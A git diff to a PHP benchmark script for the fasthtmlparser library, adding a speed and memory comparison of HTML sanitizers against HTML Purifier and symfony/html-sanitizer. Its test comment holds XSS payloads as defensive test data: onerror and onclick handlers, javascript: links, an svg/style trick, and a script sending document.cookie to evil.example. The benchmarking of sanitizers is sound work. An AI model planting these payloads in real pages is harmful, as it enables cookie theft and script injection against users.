@@ -1,10 +1,11 @@
 <?php
 
 // Benchmarks of fasthtmlparser against other PHP HTML parsers: parsing pages, scraping records (parse + extract),
-// and HTML → Markdown against league/html-to-markdown. Every scraper is first checked to return exactly the same records.
+// HTML → Markdown against league/html-to-markdown, and sanitizing untrusted HTML against HTML Purifier and
+// symfony/html-sanitizer. Every scraper is first checked to return exactly the same records.
 //
 //   composer install        (in this folder)
-//   php bench.php [seconds per measurement, default 2] [only: parse, scrape or markdown]
+//   php bench.php [seconds per measurement, default 2] [only: parse, scrape, markdown or sanitize]
 //
 // The library itself is loaded from ../src, so the benchmark always runs the working copy.
 
@@ -24,6 +25,9 @@ spl_autoload_register(static function (string $class): void {
 
 use League\HTMLToMarkdown\HtmlConverter;
 use Symfony\Component\DomCrawler\Crawler;
+use Symfony\Component\HtmlSanitizer\HtmlSanitizer;
+use Symfony\Component\HtmlSanitizer\HtmlSanitizerConfig;
+use Z3l\FastHtmlParser\Html;
 use Z3l\FastHtmlParser\HtmlDocument;
 use Z3l\FastHtmlParser\HtmlNode;
 use Z3l\FastHtmlParser\Query;
@@ -270,6 +274,56 @@ function markdownConverters(): array
     ];
 }
 
+// ----- Sanitize -----
+
+/** A user comment of 1 KB with the usual tricks in it (the same as SanitizeBenchmarks of the .NET version). */
+const COMMENT = '<p>Great post! I <b>really</b> liked the part about <a href="https://example.com/foxes" onclick="track()">foxes</a>.</p>'
+    . '<p style="color: red; background: url(javascript:alert(1))">Here is my <i>own</i> list:</p>'
+    . '<ul><li>first <img src="x" onerror="alert(1)"></li><li>second <a href="javascript:alert(2)">click</a></li>'
+    . "<li>third <script>document.location='https://evil.example/?c='+document.cookie</script></li></ul>"
+    . '<blockquote>Quote from the article: <q>foxes are quick</q> &amp; dogs are lazy &lt;3</blockquote>'
+    . '<svg><style><img src=x onerror=alert(3)></style></svg><iframe src="https://evil.example"></iframe>'
+    . '<p>Thanks, <span class="sig" data-user="42">Jane</span><br>PS: <code>&lt;b&gt;</code> is bold.</p>'
+    . '<table><tr><th>Name</th><th>Score</th></tr><tr><td>Fox</td><td>10</td></tr></table><!-- end -->';
+
+/** @return array<string, callable(string): string> */
+function sanitizers(): array
+{
+    // each with its default policy; the definitions of HTML Purifier are made once and cached (in memory here)
+    $purifierConfig = HTMLPurifier_Config::createDefault();
+    $purifierConfig->set('Cache.DefinitionImpl', null);
+    $purifier = new HTMLPurifier($purifierConfig);
+    $purifier->purify('<p>warm</p>');
+    // symfony/html-sanitizer: the safe elements and attributes of the W3C Sanitizer API, relative links kept; its
+    // limit of 20,000 chars of input is lifted (it would cut the pages)
+    $symfony = new HtmlSanitizer((new HtmlSanitizerConfig())->allowSafeElements()->allowRelativeLinks()->allowRelativeMedias()
+        ->withMaxInputLength(-1));
+    return [
+        'fasthtmlparser' => static fn (string $page): string => Html::sanitize($page),
+        'HTML Purifier' => static fn (string $page): string => $purifier->purify($page),
+        'symfony/html-sanitizer' => static fn (string $page): string => $symfony->sanitize($page),
+    ];
+}
+
+/** @param list<array{string, string}> $pages */
+function sanitizePages(array $pages, float $seconds): void
+{
+    echo "Sanitize untrusted HTML with the default policy (fasthtmlparser: parse + sanitize(); time, and the memory at the peak of a call):\n\n";
+    $sanitizers = sanitizers();
+    echo '| Page | ' . implode(' | ', array_keys($sanitizers)) . ' | ' . implode(' | ', array_map(static fn (string $n): string => "$n memory", array_keys($sanitizers))) . " |\n";
+    echo '|---|' . implode('|', array_fill(0, 2 * count($sanitizers), '---:')) . "|\n";
+    foreach ([['comment, 1 KB', COMMENT], ...$pages] as [$label, $page]) {
+        $times = [];
+        $memory = [];
+        foreach ($sanitizers as $sanitize) {
+            $times[] = fmt(measure(static fn () => $sanitize($page), $seconds));
+            $memory[] = fmtBytes(peakMemory(static fn () => $sanitize($page)));
+        }
+        echo "| $label | " . implode(' | ', $times) . ' | ' . implode(' | ', $memory) . " |\n";
+    }
+    echo "\n";
+}
+
 function main(array $argv): void
 {
     $books = read('books/index.html');
@@ -311,7 +365,20 @@ function main(array $argv): void
             throw new RuntimeException("$name: the books are not in\n$markdown");
         }
     }
-    echo "every Markdown converter gives the books\n\n";
+    echo "every Markdown converter gives the books\n";
+
+    // every sanitizer keeps the text of the page, and none keeps the script
+    foreach (sanitizers() as $name => $sanitize) {
+        foreach ([COMMENT, $books] as $page) {
+            $ours = strlen(Html::toText(Html::sanitize($page)));
+            $safe = $sanitize($page);
+            $theirs = strlen(Html::toText($safe));
+            if ($theirs < $ours / 2 || $ours < $theirs / 2 || stripos($safe, '<script') !== false || stripos($safe, 'onerror') !== false) {
+                throw new RuntimeException("$name: $theirs chars of text, $ours by fasthtmlparser\n$safe");
+            }
+        }
+    }
+    echo "every sanitizer keeps the text and drops the scripts\n\n";
 
     $jit = function_exists('opcache_get_status') ? (opcache_get_status(false)['jit']['on'] ?? false) : false;
     printf("PHP %s (%s, JIT %s); median time per call\n\n", PHP_VERSION, PHP_OS_FAMILY, $jit ? 'on' : 'off');
@@ -323,6 +390,9 @@ function main(array $argv): void
     }
     if ($only === null || $only === 'markdown') {
         markdownPages($pages, $seconds);
+    }
+    if ($only === null || $only === 'sanitize') {
+        sanitizePages($pages, $seconds);
     }
 }
 
